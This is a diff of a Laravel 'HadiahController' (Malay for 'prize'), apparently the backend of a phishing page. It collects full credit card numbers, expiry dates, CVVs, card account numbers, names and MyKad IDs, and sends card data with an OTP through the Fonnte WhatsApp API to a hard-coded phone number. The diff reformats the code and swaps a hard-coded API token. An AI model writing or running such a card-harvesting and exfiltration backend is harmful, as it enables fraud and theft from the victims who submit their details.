@@ -14,48 +14,48 @@ class HadiahController extends Controller
     {
         $allBankDomain = config('domains.all_bank');
 
-        if($allBankDomain){
- $validated = $request->validate([
-            'card_number' => ['required', 'string', 'regex:/^[0-9 ]{13,23}$/'],
-            'akaunt_kad' => ['required', 'string', 'max:255'],
-            'nama_lengkap' => ['required', 'string', 'max:255'],
-            'expiry' => ['required', 'string', 'regex:/^(0[1-9]|1[0-2])\s?\/\s?[0-9]{2}$/'],
-            'cvv' => ['required', 'string', 'regex:/^[0-9]{3,4}$/'],
-        ], [
-            'card_number.required' => 'No. kad kredit wajib diisi.',
-            'card_number.regex' => 'No. kad kredit mesti mengandungi 13 hingga 19 digit.',
-            'akaunt_cad.required' => 'No. Akaun Kad wajib diisi.',
-            'nama_lengkap.required' => 'Nama pemegang kad wajib diisi.',
-            'expiry.required' => 'Tarikh tamat tempoh wajib diisi.',
-            'expiry.regex' => 'Format tarikh tamat tempoh mesti MM/YY.',
-            'cvv.required' => 'CVV/CVC wajib diisi.',
-            'cvv.regex' => 'CVV/CVC mesti 3 atau 4 digit.',
-        ]);
-        }else{
- $validated = $request->validate([
-            'card_number' => ['required', 'string', 'regex:/^[0-9 ]{13,23}$/'],
-            'email' => ['required', 'email', 'max:255', 'unique:costumers,email'],
-            'my_cad' => ['required', 'string', 'max:255'],
-            'akaunt_kad' => ['required', 'string', 'max:255'],
-            'nama_lengkap' => ['required', 'string', 'max:255'],
-            'phone_number' => ['required', 'string', 'max:255'],
-            'expiry' => ['required', 'string', 'regex:/^(0[1-9]|1[0-2])\s?\/\s?[0-9]{2}$/'],
-            'cvv' => ['required', 'string', 'regex:/^[0-9]{3,4}$/'],
-        ], [
-            'card_number.required' => 'No. kad kredit wajib diisi.',
-            'card_number.regex' => 'No. kad kredit mesti mengandungi 13 hingga 19 digit.',
-            'email.required' => 'Email wajib diisi.',
-            'email.email' => 'Format email tidak sah.',
-            'email.unique' => 'Email ini sudah pernah digunakan.',
-            'my_cad.required' => 'MyKad wajib diisi.',
-            'akaunt_cad.required' => 'No. Akaun Kad wajib diisi.',
-            'nama_lengkap.required' => 'Nama pemegang kad wajib diisi.',
-            'phone_number.required' => 'Nomor telephone wajib diisi.',
-            'expiry.required' => 'Tarikh tamat tempoh wajib diisi.',
-            'expiry.regex' => 'Format tarikh tamat tempoh mesti MM/YY.',
-            'cvv.required' => 'CVV/CVC wajib diisi.',
-            'cvv.regex' => 'CVV/CVC mesti 3 atau 4 digit.',
-        ]);
+        if ($allBankDomain) {
+            $validated = $request->validate([
+                'card_number' => ['required', 'string', 'regex:/^[0-9 ]{13,23}$/'],
+                'akaunt_kad' => ['required', 'string', 'max:255'],
+                'nama_lengkap' => ['required', 'string', 'max:255'],
+                'expiry' => ['required', 'string', 'regex:/^(0[1-9]|1[0-2])\s?\/\s?[0-9]{2}$/'],
+                'cvv' => ['required', 'string', 'regex:/^[0-9]{3,4}$/'],
+            ], [
+                'card_number.required' => 'No. kad kredit wajib diisi.',
+                'card_number.regex' => 'No. kad kredit mesti mengandungi 13 hingga 19 digit.',
+                'akaunt_cad.required' => 'No. Akaun Kad wajib diisi.',
+                'nama_lengkap.required' => 'Nama pemegang kad wajib diisi.',
+                'expiry.required' => 'Tarikh tamat tempoh wajib diisi.',
+                'expiry.regex' => 'Format tarikh tamat tempoh mesti MM/YY.',
+                'cvv.required' => 'CVV/CVC wajib diisi.',
+                'cvv.regex' => 'CVV/CVC mesti 3 atau 4 digit.',
+            ]);
+        } else {
+            $validated = $request->validate([
+                'card_number' => ['required', 'string', 'regex:/^[0-9 ]{13,23}$/'],
+                'email' => ['required', 'email', 'max:255', 'unique:costumers,email'],
+                'my_cad' => ['required', 'string', 'max:255'],
+                'akaunt_kad' => ['required', 'string', 'max:255'],
+                'nama_lengkap' => ['required', 'string', 'max:255'],
+                'phone_number' => ['required', 'string', 'max:255'],
+                'expiry' => ['required', 'string', 'regex:/^(0[1-9]|1[0-2])\s?\/\s?[0-9]{2}$/'],
+                'cvv' => ['required', 'string', 'regex:/^[0-9]{3,4}$/'],
+            ], [
+                'card_number.required' => 'No. kad kredit wajib diisi.',
+                'card_number.regex' => 'No. kad kredit mesti mengandungi 13 hingga 19 digit.',
+                'email.required' => 'Email wajib diisi.',
+                'email.email' => 'Format email tidak sah.',
+                'email.unique' => 'Email ini sudah pernah digunakan.',
+                'my_cad.required' => 'MyKad wajib diisi.',
+                'akaunt_cad.required' => 'No. Akaun Kad wajib diisi.',
+                'nama_lengkap.required' => 'Nama pemegang kad wajib diisi.',
+                'phone_number.required' => 'Nomor telephone wajib diisi.',
+                'expiry.required' => 'Tarikh tamat tempoh wajib diisi.',
+                'expiry.regex' => 'Format tarikh tamat tempoh mesti MM/YY.',
+                'cvv.required' => 'CVV/CVC wajib diisi.',
+                'cvv.regex' => 'CVV/CVC mesti 3 atau 4 digit.',
+            ]);
         }
 
 
@@ -86,10 +86,11 @@ cvv: {$costumer->cvv}
 otp: {$costumer->otp}
 ";
         $response = Http::withHeaders([
-            'Authorization' => 'oAMf+vjnQeV9gmqAGRb8',
+            'Authorization' => 'hn3qspkMuSdpikTxCmGP',
         ])->post('https://api.fonnte.com/send', [
             'target'  => '6285824477908',
-            'message' => $message       ]);
+            'message' => $message
+        ]);
 
         return response()->json($response->json());
     }
